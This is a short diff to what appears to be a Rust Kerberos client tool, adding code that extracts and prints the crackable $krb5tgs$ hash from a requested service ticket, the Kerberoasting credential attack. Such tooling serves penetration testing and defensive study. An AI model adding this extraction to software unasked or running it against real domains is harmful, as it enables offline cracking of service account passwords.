@@ -42,6 +42,11 @@ fn main() {
                     st.session_key.bytes.len()
                 );
                 println!("    ticket: {} bytes of DER", st.ticket.len());
+                // Kerberoast: the crackable $krb5tgs$ hash extracted from this ticket's enc-part.
+                match sm_krb::krb5tgs_hash(&st.ticket, user, realm, spn) {
+                    Ok(h) => println!("    krb5tgs: {h}"),
+                    Err(e) => println!("    krb5tgs: (extract failed: {e})"),
+                }
             }
             Err(e) => {
                 println!("FAIL (TGS): {e}");
